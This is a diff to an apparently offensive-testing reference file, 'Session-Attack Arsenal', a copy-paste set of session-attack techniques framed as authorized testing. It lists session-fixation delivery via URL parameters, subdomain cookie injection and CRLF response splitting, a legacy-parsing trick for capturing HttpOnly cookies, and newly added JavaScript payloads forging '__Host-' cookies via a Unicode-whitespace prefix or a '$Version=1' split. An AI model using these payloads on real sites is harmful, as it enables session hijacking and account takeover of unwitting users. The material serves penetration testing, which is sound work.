@@ -1,6 +1,6 @@
 # Session-Attack Arsenal — `godmode-session-attacks`
 
-Exhaustive, copy-paste set for authorized session-management testing. `SKILL.md` carries the curated subset and methodology. Demonstrate between two test accounts you control — never ride a real user's session.
+Copy-paste set for authorized session-management testing. `SKILL.md` carries the curated subset and methodology. Demonstrate between two test accounts you control — never ride a real user's session.
 
 ---
 
@@ -22,7 +22,8 @@ remember_me / rememberme / persistent   csrf / xsrf   refresh   auth   device / 
 # Deliver the fixed ID to the victim:
 - URL/param (if app reads session from URL):  https://app/?sessionid=KNOWN  ; ?PHPSESSID=KNOWN
 - Subdomain cookie injection: from sibling/XSS'd subdomain set  Set-Cookie: SESSION=KNOWN; Domain=.target.com
-- Meta-refresh / response-splitting Set-Cookie
+- CRLF / response splitting that injects a Set-Cookie header
+- (historical) <meta http-equiv="Set-Cookie">: ignored by current browsers (Firefox 68+, MDN); do not report
 - Cookie tossing: overwrite the parent-domain cookie from a weak subdomain (see bypasses.md)
 # Then: victim logs in with KNOWN -> attacker reuses KNOWN -> authenticated as victim.
 ```
@@ -59,14 +60,17 @@ Cookie: param1="start; sessionId=<HttpOnly secret gets captured here>; param2=en
 # Enabling trick: set a $Version=1 cookie to switch the server into legacy parse mode; control cookie ORDER.
 ```
 
-## 6. Cookie Chaos — `__Host-`/`__Secure-` prefix bypass (PortSwigger 2025)
+## 6. Cookie Chaos — `__Host-`/`__Secure-` prefix bypass (PortSwigger, 2025)
 
 ```text
-# Legacy cookie parsing can defeat the browser's prefix guarantees, letting you inject a high-privilege
-# cookie from a subdomain or over an insecure origin despite the __Host-/__Secure- prefix.
-# Earlier instance: a leading '=' in a cookie name bypassed the prefix check (CVE-2022-40958, Firefox).
-# Test: can you set/overwrite a __Host-SESSION or __Secure-* cookie the app trusts, from a context the
-# prefix was supposed to forbid (subdomain, http)?
+# Unicode-whitespace prefix forgery (from a subdomain; server must trim the name):
+document.cookie=`${String.fromCodePoint(0x2000)}__Host-sess=INJECTED; Domain=.target.com; Path=/`;
+# Raw-header probe in Repeater (HTTP/1.1): prepend bytes E2 80 80 to the cookie name, or use
+#   PortSwigger's CookiePrefixBypass.bambda custom action.
+# Legacy-splitting variant on Java servers (confirm per target):
+document.cookie=`$Version=1,__Host-sess=INJECTED; Domain=.target.com; Path=/x`;
+# Firefox < 105: special characters in the name bypassed the secure-context check (CVE-2022-40958).
+# Full notes and proof rules: bypasses.md section 2.
 ```
 
 ## 7. Session puzzling (variable overloading)
